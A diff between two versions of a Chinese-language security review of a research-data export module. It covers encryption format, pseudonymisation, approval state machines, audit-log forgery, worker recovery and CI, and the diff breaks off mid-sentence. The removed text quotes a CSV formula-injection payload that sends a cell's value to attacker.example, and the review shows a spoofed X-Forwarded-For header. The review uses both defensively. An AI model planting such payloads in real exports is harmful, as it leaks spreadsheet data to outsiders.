@@ -1,339 +1,92 @@
-# 总体结论
+# 重新审阅结论
 
-这个仓库**不是“完全不可用的 AI 拼接项目”**。`心忆轻训`模块已经形成了较明确的领域划分，包括 `Contexts / Domain / Entity / Service / Job / Shared`，同时存在领域测试与集成测试目录，说明架构设计者确实在尝试建立边界、权限契约和可测试的函数式核心。([GitHub][1])
+本次按仓库当前默认分支 **`main`** 重新核对。需要先纠正上一版审查：仓库代码已经针对上一轮发现进行了明显整改，因此不能继续沿用旧结论。当前版本已经不是“导出安全存在基础性缺陷”的状态，而是进入了：
 
-但以“未成年人心理训练、量表测评、科研数据导出”这一业务敏感度衡量，当前版本仍有若干**上线阻断级安全与可靠性问题**。
+> **密码学基础基本合格，但数据治理、状态机、故障恢复和大数据运行模型仍不够成熟的 Beta 阶段。**
 
-我的静态审查结论：
+本次为公开仓库静态审查，没有完成真实数据库启动、接口动态测试、依赖漏洞扫描和渗透测试。因此：
 
-> **工程成熟度：6.5/10**
-> **架构设计：7.5/10**
-> **安全实现：5.5/10**
-> **数据处理可靠性：5.5/10**
-> **测试与交付：5/10**
->
-> 适合继续开发和内部演示，但不建议未经整改直接处理真实未成年人心理健康或正式科研数据。
+* 我没有发现可直接定性的 P0/致命远程漏洞；
+* 仍有 6 个值得上线前处理的 P1 问题；
+* “未发现”不等于“已证明不存在”。
 
-本次是基于公开仓库 `master` 分支的静态审查。我没有在本地完整启动数据库、后端和前端，因此以下结论以代码路径可证明的问题为主，而不是声称完成了动态渗透测试或全链路业务验收。
+## 更新后的评分
+
+| 维度       |         评分 | 判断                               |
+| -------- | ---------: | -------------------------------- |
+| 架构与领域边界  |     8.0/10 | Context 拆分和函数式核心方向明确             |
+| 密码学与文件安全 |     8.0/10 | AES-GCM、AAD、HMAC 等已正确落地          |
+| 权限与审计    |     6.5/10 | 项目隔离较好，但状态转换和审计可信度仍有问题           |
+| 隐私与数据治理  |     5.5/10 | 密码学伪匿名化合格，导出字段和删除语义仍不合格          |
+| 性能与可靠性   |     5.5/10 | 有 CAS 和行数熔断，但缺 lease、流式导出和原子文件发布 |
+| CI 与测试   |     6.0/10 | 有专项 CI，但没有真实数据库与完整集成测试           |
+| **综合**   | **6.8/10** | 可内部试用，不建议未经整改直接承载正式敏感科研数据        |
 
 ---
 
-# 一、上线阻断问题
+# 一、上一版结论中已经失效的部分
 
-## 1. 导出文件使用 AES-CBC，但没有任何认证标签
+## 1. “缺少 `pnpm-lock.yaml`，CI 必然失败”——已不成立
 
-**严重程度：P0 / High**
+当前仓库已经存在 `Admin.NET-v2/Web/pnpm-lock.yaml`，锁文件版本为 9.0；CI 使用的仍然是：
 
-当前导出格式是：
+```bash
+pnpm install --frozen-lockfile
+```
+
+因此，上一版关于“锁文件不存在”的判断必须撤回。
+
+不过 GitHub Actions 页面目前只显示一次历史运行，页面没有可靠加载出成功或失败状态，所以不能据此声称“当前 CI 已全绿”。([GitHub][1])
+
+## 2. “新导出仍使用 AES-CBC”——已修复
+
+新格式 `XYENC2` 已改为：
 
 ```text
-MAGIC + IV长度 + IV + AES-CBC密文
+MAGIC + 12-byte Nonce + 16-byte Tag + GCM Ciphertext
 ```
 
-实现中使用：
-
-```csharp
-aes.Mode = CipherMode.CBC;
-aes.Padding = PaddingMode.PKCS7;
-```
-
-写入内容只有 Magic、IV 和密文，没有 HMAC，也没有 AEAD authentication tag。解密时只检查 Magic、长度和 PKCS7 解密是否成功。
-
-这只能保证一定程度的**机密性**，不能保证：
-
-* 文件没有被篡改；
-* 密文来自可信系统；
-* IV 没有被替换；
-* 密文块没有被位翻转；
-* 水印、量表分数或参与者信息没有被修改。
-
-CBC 是可延展的加密模式。攻击者不需要知道密钥，就可以有针对性地修改解密后某些字节。即使部分篡改最终触发 padding 异常，也不能把“偶尔解密失败”当成完整性验证。
-
-.NET 已原生提供 `AesGcm`。其加密接口会生成独立的 authentication tag，解密只有在 tag 验证成功时才返回明文。([Microsoft Learn][2])
-
-### 建议
-
-建立新格式，例如：
-
-```text
-XYENC2
-Version
-KeyId
-Nonce
-Ciphertext
-AuthenticationTag
-```
-
-采用：
-
-```csharp
-AesGcm
-```
-
-并把以下信息作为 Associated Data：
+并且使用 AAD 绑定：
 
 ```text
 ExportJobId
 ProjectId
 DatasetType
-FileFormatVersion
-CreatedTime
 ```
 
-不要直接覆盖旧格式。应支持：
+密文、Nonce、Tag 或任务上下文被篡改时，GCM 验证会失败。对应单元测试覆盖了密文篡改、Nonce 篡改、错误 AAD、错误密钥等场景。
 
-* `XYENC1`：仅用于迁移期读取；
-* `XYENC2`：所有新文件强制使用；
-* 迁移完成后关闭 `XYENC1` 下载；
-* 密钥配置增加 `KeyId`，支持密钥轮换。
+这部分现在是正确实现。
 
----
+## 3. “可通过改扩展名绕过加密”——已修复
 
-## 2. 下载逻辑允许明文文件绕过加密
-
-**严重程度：P0 / High**
-
-代码不是根据文件头判断文件是否加密，而是根据文件名是否以 `.enc` 结尾：
+下载端已经不再根据 `.enc` 后缀决定是否解密，而是读取文件内容 Magic：
 
 ```csharp
-if (!IsEncryptedFile(fileUrl))
-{
-    return File.ReadAllBytesAsync(...);
-}
+if (XyExportCrypto.DetectFormat(payload) == XyExportCipherFormat.Plain)
+    throw ...
 ```
 
-也就是说，只要导出目录中存在一个没有 `.enc` 后缀的文件，系统就会直接将其作为明文下载。
+明文文件会被拒绝下载。
 
-这破坏了“科研数据导出必须静态加密”的强约束。文件扩展名不应成为安全边界。
+## 4. “多实例会直接重复领取导出任务”——主要问题已修复
 
-### 建议
-
-下载端必须：
-
-1. 所有导出记录都保存明确的 `EncryptionVersion`；
-2. 生产环境拒绝下载 `EncryptionVersion = None` 的文件；
-3. 检查文件 Magic，而不是只检查扩展名；
-4. 文件内容、数据库记录和文件路径三者绑定；
-5. 找不到认证标签或格式版本时直接拒绝。
-
----
-
-## 3. Trial HMAC 不能防止真实的恶意客户端改数
-
-**严重程度：P1 / 研究有效性风险**
-
-这不是隐蔽 bug，代码注释已经准确承认了它的边界：
-
-> sessionToken 被发给浏览器，因此无法阻止已经持有 token 的本地被试修改数据后重新签名。([GitHub][3])
-
-因此，当前 HMAC 能防止的是：
-
-* 不持有 token 的中间层修改；
-* 随意伪造请求；
-* 普通网络传输过程中无密钥篡改。
-
-不能防止的是：
-
-* 用户打开 DevTools 修改 Trial；
-* 修改 `ReactionTimeMs`、`IsCorrect`、`IsValidTrial`；
-* 使用相同 sessionToken 重新计算合法签名；
-* 自动化脚本直接生成“完美训练数据”。
-
-所以不应在产品、科研报告或合规材料中把它描述为：
-
-> “能够防止被试篡改 Trial 数据”。
-
-更准确的表述是：
-
-> “请求来源和载荷一致性校验，不构成对终端控制者的可信执行保证。”
-
-### 建议
-
-无法仅凭浏览器端密码学彻底解决，但可以显著提高造假成本：
-
-* 服务端逐 Trial 发放一次性 challenge；
-* Trial 使用单调序号和服务端 nonce；
-* 服务端记录 challenge 发放时间；
-* 每个 Trial 单独提交，而不是最后整批提交；
-* 记录页面可见性、事件时间线和心跳；
-* 对反应时分布、固定间隔、零方差、异常正确率进行统计检测；
-* 对高价值科研场景使用受控终端或监考环境。
-
----
-
-# 二、高优先级可靠性问题
-
-## 4. 导出 Worker 没有原子领取任务，多实例会重复执行
-
-**严重程度：P1 / High**
-
-Worker 每 30 秒扫描一次：
+Worker 现在使用数据库条件更新：
 
 ```csharp
-.Where(u => u.Status == Processing)
-.Take(5)
-.ToListAsync();
+UPDATE ...
+SET Status = Processing
+WHERE Id = @id
+  AND Status = Approved
 ```
 
-之后直接逐个生成文件，生成完成后才更新为 `Completed`。
+只有受影响行数等于 1 的实例获得执行权。这比单纯依赖 `Concurrent=false` 正确得多，可以防止多个 Pod 同时领取同一个 `Approved` 任务。完成和失败状态也使用了 CAS 条件。
 
-`Concurrent = false` 最多只能阻止同一个调度实例内部并发，不能证明它能阻止：
+但是，后面仍有一个不同的故障恢复问题。
 
-* 两台应用服务器；
-* Kubernetes 两个 Pod；
-* 蓝绿部署的两个版本；
-* 同一数据库上的两个调度进程；
+## 5. CSV 公式注入——已处理
 
-同时读取到同一个 `Processing` 任务。
-
-可能产生：
-
-* 同一任务生成多个文件；
-* 重复审计记录；
-* 最后写入的 `FileUrl` 覆盖先前文件；
-* 重复进行大规模数据库查询；
-* 失败实例把已成功任务改成 `Closed`；
-* 孤儿文件无法追踪和清理。
-
-### 正确模型
-
-审批通过后状态应为：
-
-```text
-Queued
-```
-
-Worker 原子执行：
-
-```sql
-UPDATE XyExportJob
-SET Status = 'Running',
-    WorkerId = @WorkerId,
-    LeaseUntil = @LeaseUntil,
-    AttemptCount = AttemptCount + 1
-WHERE Id = @Id
-  AND Status = 'Queued';
-```
-
-只有 `affectedRows == 1` 的实例才获得执行权。
-
-还应加入：
-
-```text
-WorkerId
-LeaseUntil
-AttemptCount
-LastErrorCode
-StartedTime
-CompletedTime
-OutputHash
-```
-
-并设计：
-
-* lease 超时恢复；
-* 最大重试次数；
-* 幂等对象名称；
-* 临时文件写完后原子 rename；
-* 状态更新使用旧状态作为条件；
-* 成功状态不能被失败实例覆盖。
-
----
-
-## 5. 全量导出经历多次完整内存复制，容易 OOM
-
-**严重程度：P1 / High**
-
-导出链路目前是：
-
-1. `ToListAsync()` 把全部数据库记录加载到内存；
-2. 映射成 `List<Dictionary<string, object>>`；
-3. `StringBuilder` 构造完整 CSV；
-4. `ToString()` 创建完整字符串；
-5. UTF-8 编码创建完整 `byte[]`；
-6. CBC 加密再创建完整密文字节数组；
-7. `WriteAllBytesAsync()` 一次写入。
-
-核心代码明确执行了：
-
-```csharp
-var rows = await BuildDatasetRows(...);
-var csv = BuildCsv(rows);
-var encryptedBytes = Encrypt(plainBytes, ...);
-await File.WriteAllBytesAsync(...);
-```
-
-Trial、量表和参与者查询也普遍直接 `ToListAsync()`，没有分页或最大行数限制。
-
-假设原始 Trial 数据最终形成 500 MB CSV，实际峰值内存可能远高于 500 MB，因为同时存在：
-
-* ORM 对象；
-* 匿名对象列表；
-* Dictionary；
-* UTF-16 字符串；
-* UTF-8 明文；
-* 密文；
-* GC 尚未回收的中间对象。
-
-这在并发导出时极易触发：
-
-```text
-OutOfMemoryException
-长时间 Full GC
-接口整体卡顿
-容器被 OOMKilled
-```
-
-### 建议
-
-改成真正的流式管线：
-
-```text
-数据库游标/分页
-    ↓
-CSV StreamWriter
-    ↓
-分块认证加密
-    ↓
-临时文件
-    ↓
-fsync + 原子 rename
-```
-
-同时增加：
-
-* 单任务最大行数；
-* 最大预计导出大小；
-* 单实例导出并发限制；
-* 数据库查询超时；
-* 取消令牌传递到所有 SQL；
-* 进度字段；
-* 大数据集拆包；
-* 对象存储 multipart upload。
-
-注意：标准 `AesGcm` API通常面向完整消息。大文件可设计为**分块 AEAD 格式**，每个块使用唯一 nonce，并将块序号、文件 ID 绑定为 Associated Data。
-
----
-
-## 6. CSV Formula Injection
-
-**严重程度：P1 / High**
-
-当前 CSV 转义函数只处理：
-
-* 逗号；
-* 双引号；
-* CR/LF。
-
-```csharp
-var mustQuote =
-    value.Contains(',') ||
-    value.Contains('"') ||
-    value.Contains('\r') ||
-    value.Contains('\n');
-```
-
-它没有处理以这些字符开头的单元格：
+当前消毒器覆盖了：
 
 ```text
 =
@@ -341,494 +94,837 @@ var mustQuote =
 -
 @
 Tab
-Carriage Return
+CR
+LF
 ```
 
+并针对合法负数和正数保留了豁免逻辑，也有相应单元测试。
 
+## 6. 无密钥 SHA-256 伪匿名——已修复
 
-而导出字段包含：
+当前实现已经改为：
 
-* `ParticipantNo`
-* `GradeName`
-* `Feedback`
-* `InvalidReason`
-* `StimulusId`
-* 其他数据库字符串字段。
+* HMAC-SHA256；
+* 128 bit 输出；
+* 按用途由 HKDF 派生独立子密钥；
+* 水印也由普通 SHA-256 改为 HMAC-SHA256。
 
-部分字段可能来自用户输入或可被业务管理员配置。攻击者可以写入类似：
+这一部分密码学设计基本合理。
 
-```text
-=HYPERLINK("https://attacker.example/collect?x="&A1,"点击查看")
-```
+## 7. 权限角色数组可变——已修复
 
-管理员在 Excel 或 LibreOffice 中打开 CSV 时，内容可能被当作公式解释。OWASP 将其称为 CSV Injection 或 Formula Injection，并明确列出了 `= + - @` 等触发字符。([OWASP Foundation][4])
+角色集合已经由公开的 `static readonly string[]` 改为 `FrozenSet<string>`，不再存在运行时修改数组内容的问题。
 
-### 建议
+## 8. 默认账号密码——已清空
 
-最稳妥的是生成 XLSX，并明确将所有字符串单元格写成文本类型。
-
-继续使用 CSV 时，至少：
-
-```csharp
-private static string NeutralizeSpreadsheetFormula(string value)
-{
-    if (string.IsNullOrEmpty(value))
-        return string.Empty;
-
-    var first = value[0];
-
-    if (first is '=' or '+' or '-' or '@' or '\t' or '\r' or '\n')
-        return "'" + value;
-
-    return value;
-}
-```
-
-然后再执行 CSV quoting。
-
-需要注意：不同电子表格软件对防护字符的处理不同，不存在对所有消费端都绝对可靠的通用 CSV 转义规则。([OWASP Foundation][4])
+`.env.development` 当前不再预填默认账号和密码。
 
 ---
 
-# 三、隐私与数据治理问题
+# 二、当前仍存在的 P1 问题
 
-## 7. “伪匿名化”是无密钥 SHA-256 截断，容易枚举
+## P1-1：伪匿名算法合格，但导出字段重新引入了可关联标识
 
-**严重程度：P1 / Medium–High**
+这是当前最重要的隐私设计问题。
 
-当前代码：
-
-```csharp
-var raw = $"{scope}:{projectId}:{id}";
-SHA256(raw)[..16]
-```
-
-输出只有 16 个十六进制字符，即 64 bit，而且没有随机盐或秘密密钥。
-
-问题不是 SHA-256 本身被破解，而是输入空间高度可预测。例如：
+参与者导出同时包含：
 
 ```text
-participant:1001:1
-participant:1001:2
-participant:1001:3
-...
-```
-
-拿到导出文件的人可以自行枚举项目 ID 和参与者 ID，重新计算哈希，建立映射表。
-
-同时很多导出中仍直接包含：
-
-```text
+SubjectKey
 ParticipantNo
 ProjectId
 SchoolId
 ClassId
 GradeName
-AgeRange
 Gender
+AgeRange
+IsMinor
+ConsentStatus
+GuardianConsentStatus
+RctGroupId
+RiskLevel
 ```
 
-因此 `SubjectKey` 并没有构成很强的去标识化边界。
+训练 Session 和 Trial 导出也同时包含：
+
+```text
+SubjectKey
+ParticipantNo
+精确开始时间
+精确结束时间
+精确 Trial 时间
+StimulusId
+InvalidReason
+```
+
+量表导出还包含：
+
+```text
+ParticipantNo
+Feedback
+SubmittedTime
+```
+
+
+
+问题不在于 `SubjectKey` 可逆——HMAC 本身已经解决了枚举问题。问题在于导出文件又保留了稳定的 `ParticipantNo`、学校/班级、精确时间和自由文本。
+
+例如，某班级样本较小时：
+
+```text
+SchoolId + ClassId + Gender + AgeRange + 精确训练时间
+```
+
+可能足以将一条记录与现实人员重新关联。自由文本 `Feedback` 还可能直接包含姓名、教师、家庭情况或事件描述。
+
+代码注释将这些字段称为“科研最小必要字段”，但从数据最小化角度看，这个结论过于乐观。
 
 ### 建议
 
-使用带秘密密钥的 HMAC：
+至少拆分为两种导出策略：
 
 ```text
-HMAC-SHA256(ProjectExportSecret, scope || projectId || entityId)
+ResearchDeidentified
+SubjectAccessRequest
 ```
 
-输出至少保留 128 bit：
+`ResearchDeidentified` 默认删除或泛化：
 
 ```text
-前 32 个十六进制字符
+ParticipantNo
+SchoolId
+ClassId
+精确时间戳
+自由文本 Feedback
+RiskLevel
+ConsentStatus
+GuardianConsentStatus
 ```
 
-并区分不同用途：
+需要纵向关联时仅保留：
 
 ```text
-研究内部长期纵向关联 Key
-单次外部导出 Key
-跨机构共享 Key
+SubjectKey
+相对天数
+研究时间点 T0/T1/T2
+年龄区间
+必要的实验组编码
+必要结果变量
 ```
 
-三者不应相同。
-
-对于外部数据集，还应默认删除或泛化：
-
-* ParticipantNo；
-* 精确学校和班级；
-* 小样本年级；
-* 精确时间；
-* 极端年龄组合；
-* 可自由输入的 Feedback；
-* 可间接识别个人的行为轨迹。
+学校、班级、风险等级等字段必须由导出审批策略逐项授权，而不是作为所有科研导出的默认列。
 
 ---
 
-## 8. CSV 水印不是不可伪造的数字签名
+## P1-2：“删除申请”实际上只是部分去标识化
 
-当前水印中写入：
+删除申请审批通过后，代码调用：
 
-```text
-SHA256(csv)
+```csharp
+AnonymizeParticipant(participant);
 ```
 
-但它是普通无密钥哈希。任何能修改文件的人都可以：
+随后将请求标记为 `Completed`，审计描述是“个人数据删除申请已完成去标识化”。
 
-1. 修改数据；
-2. 重新计算 SHA-256；
-3. 替换水印哈希。
+实际清理内容包括：
 
-因此它只能用于检测偶然损坏，不能证明：
+* `UserId = 0`
+* 替换 `ParticipantNo`
+* 清空年级、性别、年龄段
+* 撤回同意状态
+* 清空部分系统用户字段
+* 禁用训练计划
 
-* 文件由系统生成；
-* 文件未被有权限访问文件的人修改；
-* 文件对应某个真实审批任务。
+但没有看到该流程处理：
 
-水印又被包含在未认证的 CBC 密文中，使其完整性问题更加明显。相关实现位于导出 Worker 和文件存储逻辑中。
+* `SchoolId`
+* `ClassId`
+* 参与者主键 `Id`
+* 训练 Session
+* Trial 明细
+* 量表回答
+* 量表自由文本 `Feedback`
+* 风险预警
+* 同意记录及监护人记录
+* 审计事件
+* 积分台账
+
+所有这些关联表仍可通过稳定的 `ParticipantId` 继续串联。
+
+这并不一定意味着业务必须物理删除所有科研数据。某些研究数据可能因科研完整性、法定留存或伦理审批需要继续保存。但此时它应该被定义为：
+
+> 撤回直接身份绑定并保留去标识化科研记录。
+
+而不应把它描述成完整意义上的“个人数据删除已完成”。
 
 ### 建议
 
-建立导出清单：
+明确设计三种不同操作：
+
+```text
+WithdrawConsent
+DeactivateAccount
+ErasePersonalData
+```
+
+其中 `ErasePersonalData` 应拥有逐表策略：
+
+```text
+DirectIdentifier      -> 删除
+FreeText              -> 删除或人工审查
+OperationalRecord     -> 删除或不可逆匿名化
+ResearchOutcome       -> 根据伦理/留存规则匿名保留
+AuditRecord           -> 最小化保留
+```
+
+应增加自动化测试，证明删除后无法再通过用户、班级、时间、自由文本或外部映射重新识别。
+
+---
+
+## P1-3：审批状态机可以被重复执行和回退
+
+### 导出审批
+
+当前 `ApproveExport` 的逻辑是：
+
+```csharp
+var entity = GetById(id);
+entity.Status = Approved or Rejected;
+UpdateColumns(Status);
+```
+
+没有要求旧状态必须是 `Pending`。
+
+因此理论上可以：
+
+```text
+Completed -> Approved
+Rejected  -> Approved
+Processing -> Rejected
+Completed -> Rejected
+```
+
+特别是：
+
+```text
+Completed -> Approved
+```
+
+会让 Worker 再生成一次导出文件。旧文件又没有在重新生成前删除，可能形成孤儿文件和重复审计。
+
+### 数据申请审批
+
+`ApproveDataRequest` 同样没有验证当前状态，审批通过后会再次执行：
+
+```text
+Export  -> 再创建一个导出任务
+Delete  -> 再执行一次匿名化
+Withdraw -> 再次执行退出逻辑
+```
+
+
+
+### 修复方式
+
+所有状态转换都必须是带旧状态条件的数据库 CAS：
+
+```csharp
+var affected = await db.Updateable<XyExportJob>()
+    .SetColumns(x => x.Status == XyReviewStatusEnum.Approved)
+    .Where(x =>
+        x.Id == input.Id &&
+        x.Status == XyReviewStatusEnum.Pending)
+    .ExecuteCommandAsync();
+
+if (affected != 1)
+    throw Oops.Oh("任务状态已变化，不能重复审批");
+```
+
+还应保存：
+
+```text
+ApprovedBy
+ApprovedTime
+ApprovalRemark
+RowVersion
+```
+
+建议把合法状态转换集中成状态机：
+
+```text
+Pending -> Approved
+Pending -> Rejected
+Approved -> Processing
+Processing -> Completed
+Processing -> Failed
+Completed -> Expired
+```
+
+禁止任意反向写状态。
+
+---
+
+## P1-4：下载审计记录可以被接口人为制造
+
+当前同时存在两个路径：
+
+### 真正下载文件
+
+```http
+GET export/download/{id}
+```
+
+它读取并返回文件，同时写入下载日志。
+
+### 单独记录下载
+
+```http
+POST download-log
+```
+
+这个接口不传输文件，但也会直接插入一条 `XyExportDownloadLog`。
+
+因此具有合规权限的客户端可以反复调用：
+
+```http
+POST download-log
+```
+
+制造任意数量的“已下载”记录，即使从未真正获得文件。
+
+这意味着下载日志不能作为可靠的证据回答：
+
+> 谁在什么时间真正获得了哪一份导出文件？
+
+### 建议
+
+删除公开的 `download-log` 写接口。
+
+只有实际下载路径能够写权威审计：
+
+```text
+Authorization passed
+    ↓
+File successfully opened and verified
+    ↓
+Download response started
+    ↓
+Server-side audit appended
+```
+
+如果前端确实需要埋点，应写入不同的表和事件名称，例如：
+
+```text
+ExportDownloadButtonClicked
+```
+
+不能与权威下载审计混用。
+
+---
+
+## P1-5：审计 IP 地址可以被伪造
+
+当前逻辑直接读取客户端请求头：
+
+```csharp
+var forwardedFor = Request.Headers["X-Forwarded-For"];
+return forwardedFor.Split(',')[0];
+```
+
+
+
+如果前置网关没有严格删除和重建该头，客户端可以直接发送：
+
+```http
+X-Forwarded-For: 1.2.3.4
+```
+
+使审计日志记录任意 IP。
+
+ASP.NET Core 官方推荐通过 Forwarded Headers Middleware 处理，并限制 `KnownProxies`、`KnownNetworks` 和转发层数，而不是由业务代码直接信任原始头。([Microsoft Learn][2])
+
+### 建议
+
+业务代码只读取：
+
+```csharp
+HttpContext.Connection.RemoteIpAddress
+```
+
+然后在基础设施层配置：
+
+```csharp
+services.Configure<ForwardedHeadersOptions>(options =>
+{
+    options.ForwardedHeaders = ForwardedHeaders.XForwardedFor;
+    options.ForwardLimit = 1;
+    options.KnownProxies.Add(proxyIp);
+});
+```
+
+并确保 Nginx、Ingress 或负载均衡器覆盖而不是追加不可信的外部 XFF。
+
+---
+
+## P1-6：Worker 能防重复领取，但不能从进程崩溃中恢复
+
+当前 Worker 原子执行：
+
+```text
+Approved -> Processing
+```
+
+这是正确的。
+
+但如果进程在以下阶段崩溃：
+
+```text
+已标记 Processing
+文件尚未完成
+完成状态尚未写回
+```
+
+任务会永久停留在 `Processing`。
+
+原因是：
+
+1. Worker 只扫描 `Approved`；
+2. `XyExportJob` 没有 `WorkerId`；
+3. 没有 `LeaseUntil`；
+4. 没有心跳；
+5. 没有 `AttemptCount`；
+6. 没有超时重领逻辑。
+
+### 建议的数据模型
+
+```text
+Status
+WorkerId
+LeaseUntil
+StartedTime
+HeartbeatTime
+AttemptCount
+LastErrorCode
+LastErrorTime
+CompletedTime
+OutputHash
+```
+
+领取条件：
+
+```sql
+WHERE Status = 'Approved'
+   OR (
+       Status = 'Processing'
+       AND LeaseUntil < CURRENT_TIMESTAMP
+      )
+```
+
+领取后定期延长 lease。失败达到最大次数后进入：
+
+```text
+DeadLetter / FailedPermanent
+```
+
+而不是无限重试或永久卡死。
+
+---
+
+# 三、当前 P2 问题
+
+## P2-1：导出仍然是完整内存模型，500,000 行熔断并不足够
+
+当前导出链路：
+
+```text
+ToListAsync
+    ↓
+List<anonymous object>
+    ↓
+List<Dictionary<string, object>>
+    ↓
+StringBuilder
+    ↓
+完整 string
+    ↓
+UTF-8 byte[]
+    ↓
+cipher byte[]
+    ↓
+WriteAllBytesAsync
+```
+
+
+
+下载端又执行：
+
+```text
+ReadAllBytesAsync
+    ↓
+完整解密 byte[]
+    ↓
+FileContentResult
+```
+
+
+
+即使 Trial 上限为 500,000 行，峰值内存也不只是最终 CSV 大小。运行时会同时持有 ORM 结果、字典、UTF-16 字符串、UTF-8 明文和密文。
+
+而且当前 `MaxExportRows = 500_000` 只应用于 Trial 导出。参与者、Session、量表、个人数据等路径没有统一行数或字节数限制。
+
+### 建议
+
+短期增加：
+
+```text
+所有数据集统一 Count 限制
+预计明文字节数限制
+单实例导出并发限制
+单任务执行超时
+```
+
+长期改为：
+
+```text
+数据库分页/游标
+    ↓
+CSV StreamWriter
+    ↓
+分块 AEAD
+    ↓
+临时文件
+    ↓
+原子发布
+```
+
+标准单次 `AesGcm.Encrypt` 要求完整输入和同长度输出缓冲区，因此大文件需要定义分块帧，每块使用唯一 Nonce，并把文件 ID、块序号和任务上下文放入 AAD。([Microsoft Learn][3])
+
+---
+
+## P2-2：文件直接写最终路径，不是原子发布
+
+当前代码直接：
+
+```csharp
+await File.WriteAllBytesAsync(physicalPath, encryptedBytes, cancellationToken);
+```
+
+
+
+如果进程在写入过程中退出，最终路径可能存在一个不完整文件。虽然任务大概率仍停留在 `Processing`，但磁盘会留下残缺文件；重试或人工恢复后也可能形成孤儿文件。
+
+应改为：
+
+```text
+生成唯一 .tmp
+写入并 Flush
+验证长度/哈希
+同卷 Move 到最终文件名
+更新数据库 Completed
+失败时删除 .tmp
+```
+
+同一文件系统内的 rename/move 更适合用于最终发布，而“复制后删除”并不具备同等原子性。([Microsoft Learn][4])
+
+---
+
+## P2-3：遗留 CBC 读取能力没有显式关闭开关
+
+新文件强制使用 `XYENC2`，这一点没有问题。
+
+但解密逻辑仍自动接受：
+
+```text
+XYENC1 -> AES-CBC
+```
+
+而 `XYENC1` 没有认证标签，也不验证 AAD。
+
+如果确实存在历史文件，迁移期保留读取是合理的。但当前代码没有看到：
+
+```text
+AllowLegacyV1
+LegacyReadDeadline
+LegacyFileMigrationStatus
+```
+
+因此这一“临时兼容路径”可能永久存在。
+
+### 建议
+
+增加配置：
 
 ```json
 {
-  "exportJobId": 123,
-  "projectId": 10,
-  "datasetType": "triallongtable",
-  "createdAt": "...",
-  "rowCount": 100000,
-  "plaintextSha256": "...",
-  "ciphertextSha256": "...",
-  "schemaVersion": "2",
-  "encryptionVersion": "XYENC2",
-  "keyId": "export-key-2026-01"
+  "XinYi": {
+    "Export": {
+      "AllowLegacyV1Read": false
+    }
+  }
 }
 ```
 
-然后由服务器私钥或独立 HMAC 审计密钥对 manifest 签名。验证密钥与文件加密密钥应分离。
+迁移期间临时打开，并对每次 V1 读取写专门审计；迁移完成后彻底关闭。
 
 ---
 
-# 四、交付与 CI 问题
+## P2-4：缺少密钥版本，轮换密钥会使旧文件不可读
 
-## 9. 前端 CI 按当前仓库结构大概率必然失败
-
-**严重程度：P1 / 构建阻断**
-
-CI 明确执行：
-
-```yaml
-pnpm install --frozen-lockfile
-```
-
-
-
-但当前 `Admin.NET-v2/Web` 目录列表中有：
+`XYENC2` 帧中只有：
 
 ```text
-package.json
-pnpm-workspace.yaml
+Magic
+Nonce
+Tag
+Ciphertext
 ```
 
-没有看到：
+没有 `KeyId`。`XyExportJob` 也没有记录密钥版本。系统只从单一配置或环境变量获取当前密钥。
+
+一旦替换：
 
 ```text
-pnpm-lock.yaml
+XINYI_EXPORT_AES_KEY
 ```
 
-([GitHub][5])
+旧文件将无法解密。
 
-pnpm 官方文档说明，启用 `--frozen-lockfile` 时，如果 lockfile 不存在、需要更新或与 manifest 不一致，安装会失败。([pnpm][6])
+虽然当前下载链接只开放 10 分钟，风险窗口不算大，但轮换时仍可能影响正在处理或刚完成的任务。
 
-因此，按当前 `master` 内容推断，前端 CI 会在安装依赖阶段失败。
+建议格式升级为：
 
-GitHub Actions 页面显示仓库存在一次运行，但公开页面抓取时状态区域加载失败，无法从该页面可靠确认该运行最终成功还是失败。([GitHub][7])
-
-### 修复
-
-本地使用 CI 指定版本：
-
-```bash
-corepack enable
-corepack prepare pnpm@11.5.0 --activate
-cd Admin.NET-v2/Web
-pnpm install
-git add pnpm-lock.yaml
-git commit
+```text
+XYENC3
+Version
+KeyId
+Nonce
+Tag
+Ciphertext
 ```
 
-然后本地验证：
+由 `KeyId` 在密钥环中选择解密密钥。
 
-```bash
-pnpm install --frozen-lockfile
-pnpm exec eslint ...
-pnpm run build
-```
-
-不要把 CI 改成普通 `pnpm install` 来绕过问题。锁文件应进入版本控制，以确保可重复构建。
+此外，当前会对任意字符串执行 SHA-256 后作为 AES 密钥。这样只保证输出长度为 256 bit，并不增加原始口令的熵。应要求配置为随机生成的 32-byte Base64 密钥，或接入 KMS/密钥库。
 
 ---
 
-## 10. CI 名称看起来完整，实际只覆盖了少量测试
+## P2-5：量表导出算法存在不必要的高复杂度
 
-Workflow 名称为：
+计算 Cronbach α 时：
 
-```text
-Backend Domain + Contract Tests
+```csharp
+foreach (var responseId in ids)
+{
+    var byQ = answers
+        .Where(a => a.ResponseId == responseId)
+        .ToDictionary(...);
+}
 ```
 
-实际过滤器只运行：
+这会对 `answers` 重复全表扫描，复杂度接近：
+
+```text
+响应数量 × 答案数量
+```
+
+
+
+应先分组：
+
+```csharp
+var answersByResponse = answers
+    .GroupBy(x => x.ResponseId)
+    .ToDictionary(...);
+```
+
+另外，完整性导出先把所有 ParticipantId 和 SessionId 拉进内存，再生成大型 `IN (...)` 条件统计 Trial 和量表数量。项目较大时可能导致 SQL 参数过多或查询计划恶化。
+
+应改为数据库侧 Join/Exists/GroupBy 聚合，而不是将 ID 列表传回应用层再拼回 SQL。
+
+---
+
+# 四、Trial 完整性：实现诚实，但不能称为“防被试造假”
+
+当前代码已经明确说明：
+
+> 浏览器持有 sessionToken，因此无法阻止控制浏览器的被试修改数据后重新签名。
+
+
+
+因此这不是代码作者隐瞒的 bug，而是产品威胁模型的边界。
+
+当前 HMAC 能保证：
+
+* 非持有 token 的客户端难以伪造；
+* 普通中间层不能静默修改载荷；
+* 后端能验证请求和签名一致。
+
+不能保证：
+
+* 被试没有修改反应时；
+* 被试没有修改正确率；
+* 被试没有自动生成 Trial；
+* 数据确实来自真实的浏览器交互事件。
+
+科研文档中应将其描述为：
+
+> 请求完整性和非授权伪造防护。
+
+不要描述为：
+
+> 防止被试修改实验数据。
+
+需要更强保证时，应使用服务端逐 Trial challenge、单调序号、一次性 nonce、服务端时间窗、实时提交和统计异常检测。
+
+---
+
+# 五、CI 当前的真实覆盖范围
+
+当前 CI 做了：
+
+* 固定 .NET SDK 10.0.302；
+* Restore；
+* 构建 Application；
+* 构建 Test；
+* 运行 Domain 和少量 HTTP Forbidden 契约测试；
+* 前端专项 ESLint；
+* 前端生产构建；
+* 使用 frozen lockfile。
+
+这是有效的基础门禁。
+
+但工作流开头明确说明：
+
+```text
+不启动全站
